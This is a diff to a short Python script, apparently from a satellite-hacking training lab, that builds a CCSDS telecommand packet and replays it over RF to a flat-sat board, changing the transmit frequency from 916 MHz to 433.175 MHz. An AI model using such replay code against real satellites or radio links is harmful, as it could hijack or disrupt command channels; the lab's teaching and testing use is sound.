@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """
 Attack 06: Telecommand Replay (RF Variant via Radio 1 RF Uplink)
-Re-transmits captured uplink RF frame on 916 MHz over-the-air.
+Re-transmits captured uplink RF frame on 433.175 MHz over-the-air.
 """
 import os
 import sys
@@ -12,10 +12,10 @@ from pwnsat_packets import build_ccsds_packet
 from pwnsat_rf import FlatSatRF
 
 def main():
-    print("[+] Attack 06: Telecommand Replay Attack (Over-The-Air RF 916 MHz Variant)")
+    print("[+] Attack 06: Telecommand Replay Attack (Over-The-Air RF 433.175 MHz Variant)")
     rf = FlatSatRF()
     packet = build_ccsds_packet(apid=0x01, payload=b"\x10\x00")
-    print("[*] Replaying captured RF payload over 916.0 MHz uplink...")
+    print("[*] Replaying captured RF payload over 433.175 MHz uplink...")
     rf.transmit_rf(packet)
     print("[✓] RF Replay frame transmitted. NeoPixel LED set to Blue.")
 
